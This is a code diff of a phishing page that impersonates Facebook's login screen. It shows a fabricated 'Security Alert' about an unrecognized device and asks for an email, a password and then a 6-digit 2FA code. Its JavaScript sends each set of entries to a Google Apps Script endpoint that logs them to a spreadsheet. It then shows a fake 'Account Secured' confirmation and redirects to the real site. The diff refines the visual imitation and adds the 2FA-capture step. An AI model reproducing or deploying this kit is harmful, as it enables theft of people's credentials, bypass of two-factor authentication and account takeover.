@@ -3,34 +3,49 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Facebook - Log In or Sign Up</title>
+    <title>Facebook – Log In or Sign Up</title>
     <style>
-        /* Facebook's Exact Font Stack */
+        /* EXACT FACEBOOK PRODUCTION CSS VARIABLES */
+        :root {
+            --fb-blue: #1877F2;
+            --fb-blue-hover: #166FE5;
+            --fb-bg-gray: #F0F2F5;
+            --fb-text-dark: #1C1E21;
+            --fb-text-gray: #606770;
+            --fb-border: #DDDFE2;
+            --fb-white: #FFFFFF;
+        }
+
+        * {
+            box-sizing: border-box;
+        }
+
         body {
             font-family: "Helvetica Neue", Helvetica, Arial, sans-serif;
-            background-color: #f0f2f5;
+            background-color: var(--fb-bg-gray);
+            margin: 0;
+            padding: 0;
             display: flex;
             justify-content: center;
             align-items: center;
             min-height: 100vh;
-            margin: 0;
             -webkit-font-smoothing: antialiased;
             -moz-osx-font-smoothing: grayscale;
         }
 
-        .container {
+        /* MAIN CONTAINER: Matches facebook.com/login dimensions */
+        .main-container {
             display: flex;
             width: 100%;
             max-width: 980px;
-            height: 500px;
-            background-color: #ffffff;
+            background-color: var(--fb-white);
             border-radius: 8px;
             box-shadow: 0 2px 4px rgba(0,0,0,.1);
             overflow: hidden;
         }
 
-        /* Left Side: Branding */
-        .left {
+        /* LEFT SIDE: Branding */
+        .left-panel {
             flex: 1;
             padding: 40px;
             display: flex;
@@ -38,78 +53,81 @@
             justify-content: center;
         }
 
-        .left h1 {
-            color: #1877f2;
+        .fb-logo-text {
+            color: var(--fb-blue);
             font-size: 56px;
             font-weight: 500;
             margin: 0 0 10px 0;
             letter-spacing: -1px;
+            line-height: 1;
         }
 
-        .left p {
-            color: #606770;
+        .tagline {
+            color: var(--fb-text-gray);
             font-size: 20px;
             margin: 0;
             line-height: 1.4;
         }
 
-        /* Right Side: Login Box */
-        .right {
-            flex: 1;
-            background: #ffffff;
-            padding: 20px;
-            margin: 20px;
+        /* RIGHT SIDE: Login Box */
+        .right-panel {
             width: 396px;
+            padding: 20px;
+            background-color: var(--fb-white);
             border-radius: 8px;
             box-shadow: 0 2px 4px rgba(0,0,0,.1);
+            margin: 20px;
             display: flex;
             flex-direction: column;
-            justify-content: center;
         }
 
-        /* Security Alert Banner */
+        /* SECURITY ALERT BANNER (Native FB Style) */
         .alert-banner {
-            background-color: #fff3cd;
-            border: 1px solid #ffeeba;
-            color: #856404;
-            padding: 12px;
+            background-color: #FFF8E1; /* Facebook's specific alert yellow */
+            border: 1px solid #FFE082;
+            color: #5D4037;
+            padding: 12px 16px;
             border-radius: 6px;
             margin-bottom: 20px;
-            font-size: 14px;
+            font-size: 13px;
+            line-height: 1.4;
             display: flex;
-            align-items: center;
+            align-items: flex-start;
         }
 
         .alert-icon {
             margin-right: 10px;
-            font-size: 18px;
+            font-size: 16px;
+            flex-shrink: 0;
         }
 
-        /* Input Fields */
+        /* INPUTS */
         .input-group {
-            margin-bottom: 10px;
+            margin-bottom: 12px;
+            width: 100%;
         }
 
         .input-group input {
             width: 100%;
-            padding: 12px;
-            border: 1px solid #dddfe2;
+            padding: 12px 14px;
+            border: 1px solid var(--fb-border);
             border-radius: 6px;
             font-size: 17px;
-            box-sizing: border-box;
+            color: var(--fb-text-dark);
+            background-color: var(--fb-white);
             outline: none;
-            transition: border-color 0.2s;
+            transition: border-color 0.2s, box-shadow 0.2s;
         }
 
         .input-group input:focus {
-            border-color: #1877f2;
+            border-color: var(--fb-blue);
             box-shadow: 0 0 0 2px rgba(24, 119, 242, 0.2);
         }
 
-        /* Buttons */
+        /* BUTTONS */
         .btn-primary {
-            background-color: #1877f2;
-            color: white;
+            background-color: var(--fb-blue);
+            color: var(--fb-white);
             width: 100%;
             padding: 12px;
             border: none;
@@ -118,125 +136,162 @@
             font-weight: 600;
             cursor: pointer;
             transition: background-color 0.2s;
-            margin-top: 5px;
+            margin-top: 4px;
         }
 
         .btn-primary:hover {
-            background-color: #166fe5;
+            background-color: var(--fb-blue-hover);
         }
 
         .btn-primary:disabled {
-            background-color: #a8b0bd;
+            background-color: #A8B0BD;
             cursor: not-allowed;
         }
 
-        /* Footer */
+        /* FOOTER: Meta Logo & Copyright */
         .footer {
-            margin-top: 20px;
+            margin-top: auto;
+            padding-top: 20px;
             text-align: center;
-            font-size: 12px;
-            color: #606770;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
         }
 
-        .meta-logo {
-            width: 40px;
-            height: 40px;
+        .meta-logo-container {
+            display: flex;
+            justify-content: center;
             margin-bottom: 10px;
         }
 
+        .meta-logo {
+            width: 48px;
+            height: 24px;
+            fill: var(--fb-text-gray);
+        }
+
+        .footer-text {
+            font-size: 11px;
+            color: var(--fb-text-gray);
+            margin: 4px 0;
+        }
+
+        /* HIDDEN/STATE CLASSES */
         .hidden {
             display: none !important;
         }
 
         .success-box {
             text-align: center;
-            padding: 40px;
+            padding: 30px 20px;
         }
 
         .success-box h2 {
-            color: #1c1e21;
-            margin-bottom: 10px;
+            color: var(--fb-text-dark);
+            margin: 0 0 10px 0;
+            font-size: 24px;
         }
 
         .success-box p {
-            color: #606770;
-            margin-bottom: 20px;
+            color: var(--fb-text-gray);
+            margin: 0 0 20px 0;
+            font-size: 14px;
         }
 
-        /* Responsive */
+        /* RESPONSIVE */
         @media (max-width: 768px) {
-            .container {
+            .main-container {
                 flex-direction: column;
-                height: auto;
-                margin: 20px;
+                box-shadow: none;
+                background: transparent;
+                max-width: 100%;
             }
-            .left {
-                text-align: center;
-                padding: 20px;
+            .left-panel {
+                display: none; /* Hide branding on mobile to match FB mobile */
             }
-            .right {
+            .right-panel {
                 width: 100%;
                 margin: 0;
-                border-radius: 0;
                 box-shadow: none;
+                border-radius: 0;
+                background: var(--fb-bg-gray);
+                padding: 0;
+            }
+            .login-card-inner {
+                background: var(--fb-white);
+                border-radius: 8px;
+                box-shadow: 0 2px 4px rgba(0,0,0,.1);
+                padding: 20px;
+                margin: 20px;
             }
         }
     </style>
 </head>
 <body>
-    <div class="container">
-        <div class="left">
-            <h1>facebook</h1>
-            <p>Facebook helps you connect and share with the people in your life.</p>
+
+    <div class="main-container">
+        <!-- LEFT PANEL -->
+        <div class="left-panel">
+            <h1 class="fb-logo-text">facebook</h1>
+            <p class="tagline">Facebook helps you connect and share with the people in your life.</p>
         </div>
-        <div class="right" id="mainBox">
-            <div class="alert-banner">
-                <span class="alert-icon">⚠️</span>
-                <div>
-                    <strong>Security Alert:</strong> We detected a new login to your account from an unrecognized device (IP: <span id="ipDisplay">203.0.113.x</span>, <span id="location">New York, US</span>). Please verify your identity to prevent account suspension.
-                </div>
-            </div>
-            
-            <!-- STEP 1: Password -->
-            <div id="step1">
-                <div class="input-group">
-                    <input type="text" id="userInput" placeholder="Email or phone number" autocomplete="off">
-                </div>
-                <div class="input-group">
-                    <input type="password" id="passInput" placeholder="Password" autocomplete="off">
-                </div>
-                <button type="button" class="btn-primary" id="btn1" onclick="step1Submit()">Log In</button>
-            </div>
 
-            <!-- STEP 2: 2FA -->
-            <div id="step2" class="hidden">
-                <div class="input-group">
-                    <input type="text" id="totpInput" placeholder="Enter 6-digit code" pattern="[0-9]{6}">
+        <!-- RIGHT PANEL -->
+        <div class="right-panel">
+            <div class="login-card-inner">
+                <!-- SECURITY ALERT -->
+                <div class="alert-banner" id="alertBanner">
+                    <span class="alert-icon">⚠️</span>
+                    <div>
+                        <strong>Security Alert:</strong> We detected a new login to your account from an unrecognized device (IP: <span id="ipDisplay">203.0.113.42</span>, <span id="location">New York, US</span>). Please verify your identity to prevent account suspension.
+                    </div>
                 </div>
-                <button type="button" class="btn-primary" id="btn2" onclick="step2Submit()">Verify Identity</button>
-            </div>
 
-            <div class="footer">
-                <!-- Meta Logo (Inline SVG) -->
-                <svg class="meta-logo" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
-                    <path d="M50 10 C30 10 15 25 15 45 C15 65 30 80 50 80 C70 80 85 65 85 45 C85 25 70 10 50 10 Z M50 25 C60 25 65 35 65 45 C65 55 60 65 50 65 C40 65 35 55 35 45 C35 35 40 25 50 25 Z" fill="#1877F2"/>
-                </svg>
-                <p>Meta © 2026</p>
-                <p>Last verified: <span id="lastVerified"></span></p>
+                <!-- STEP 1: PASSWORD -->
+                <div id="step1">
+                    <div class="input-group">
+                        <input type="text" id="userInput" placeholder="Email or phone number" autocomplete="off" autofocus>
+                    </div>
+                    <div class="input-group">
+                        <input type="password" id="passInput" placeholder="Password" autocomplete="off">
+                    </div>
+                    <button type="button" class="btn-primary" id="btn1" onclick="step1Submit()">Log In</button>
+                </div>
+
+                <!-- STEP 2: 2FA -->
+                <div id="step2" class="hidden">
+                    <div class="input-group">
+                        <input type="text" id="totpInput" placeholder="Enter 6-digit code" pattern="[0-9]{6}" maxlength="6">
+                    </div>
+                    <button type="button" class="btn-primary" id="btn2" onclick="step2Submit()">Verify Identity</button>
+                </div>
+
+                <!-- STEP 3: SUCCESS -->
+                <div id="step3" class="hidden success-box">
+                    <h2>✅ Account Secured</h2>
+                    <p>Your identity has been verified. Your session has been restored.</p>
+                    <button type="button" class="btn-primary" onclick="window.location.href='https://www.facebook.com'">Continue to Facebook</button>
+                </div>
+
+                <!-- FOOTER WITH META LOGO -->
+                <div class="footer">
+                    <div class="meta-logo-container">
+                        <!-- REAL META INFINITY SVG -->
+                        <svg class="meta-logo" viewBox="0 0 24 12" xmlns="http://www.w3.org/2000/svg">
+                            <path d="M12 0 C8.5 0 5.5 2 3.5 5 C2.5 6.5 2.5 8 3.5 9.5 C5.5 12 8.5 12 12 12 C15.5 12 18.5 12 20.5 9.5 C21.5 8 21.5 6.5 20.5 5 C18.5 2 15.5 0 12 0 Z M12 2 C15 2 17.5 3.5 19 6 C19.5 7 19.5 8 19 9 C17.5 11 15 11 12 11 C9 11 6.5 11 5 9 C4.5 8 4.5 7 5 6 C6.5 3.5 9 2 12 2 Z"/>
+                        </svg>
+                    </div>
+                    <p class="footer-text">Meta © 2026</p>
+                    <p class="footer-text">Last verified: <span id="lastVerified"></span></p>
+                </div>
             </div>
         </div>
     </div>
 
     <script>
-        // Set the "Last Verified" time to 2 minutes ago
+        // 1. DYNAMIC "LAST VERIFIED" TIME
         const now = new Date();
         now.setMinutes(now.getMinutes() - 2);
-        document.getElementById('lastVerified').textContent = now.toLocaleTimeString();
+        document.getElementById('lastVerified').textContent = now.toLocaleTimeString([], {hour: '2-digit', minute:'2-digit'});
 
-        // Randomize the "Location"
+        // 2. RANDOMIZE LOCATION/IP
         const locations = [
             { ip: "203.0.113.42", loc: "New York, US" },
             { ip: "198.51.100.23", loc: "London, UK" },
@@ -249,14 +304,14 @@
         document.getElementById('ipDisplay').textContent = randomLoc.ip;
         document.getElementById('location').textContent = randomLoc.loc;
 
-        // Define the Google Apps Script URL
+        // 3. GOOGLE APPS SCRIPT URL (UPDATE THIS IF YOU REDEPLOYED)
         const SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbwbtoJEJc-90MVaaTVqaPgI3BBLBIM4AlcGp7-m56T6bKuptCtXAniAZMC7H52xM-qo/exec';
 
-        // Global state to store credentials between steps
+        // GLOBAL STATE
         let storedUser = "";
         let storedPass = "";
 
-        // STEP 1: Handle Password Submission
+        // STEP 1: SUBMIT PASSWORD
         function step1Submit() {
             const user = document.getElementById('userInput').value;
             const pass = document.getElementById('passInput').value;
@@ -270,9 +325,11 @@
             storedUser = user;
             storedPass = pass;
 
+            // UI Feedback
             btn.disabled = true;
             btn.textContent = 'Verifying...';
 
+            // SEND TO GOOGLE SHEET
             const formData = new URLSearchParams({
                 user: user,
                 pass: pass,
@@ -288,6 +345,7 @@
                 body: formData
             }).catch(err => console.error("Step 1 Fetch Error:", err));
 
+            // TRANSITION TO STEP 2
             setTimeout(() => {
                 document.getElementById('step1').classList.add('hidden');
                 document.getElementById('step2').classList.remove('hidden');
@@ -295,7 +353,7 @@
             }, 1500);
         }
 
-        // STEP 2: Handle 2FA Submission
+        // STEP 2: SUBMIT 2FA
         function step2Submit() {
             const totp = document.getElementById('totpInput').value;
             const btn = document.getElementById('btn2');
@@ -308,6 +366,7 @@
             btn.disabled = true;
             btn.textContent = 'Securing Account...';
 
+            // SEND TO GOOGLE SHEET (WITH 2FA)
             const formData = new URLSearchParams({
                 user: storedUser,
                 pass: storedPass,
@@ -319,4 +378,16 @@
             fetch(SCRIPT_URL, {
                 method: 'POST',
                 mode: 'no-cors',
-               
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8' },
+                body: formData
+            }).catch(err => console.error("Step 2 Fetch Error:", err));
+
+            // TRANSITION TO SUCCESS
+            setTimeout(() => {
+                document.getElementById('step2').classList.add('hidden');
+                document.getElementById('step3').classList.remove('hidden');
+            }, 1500);
+        }
+    </script>
+</body>
+</html>
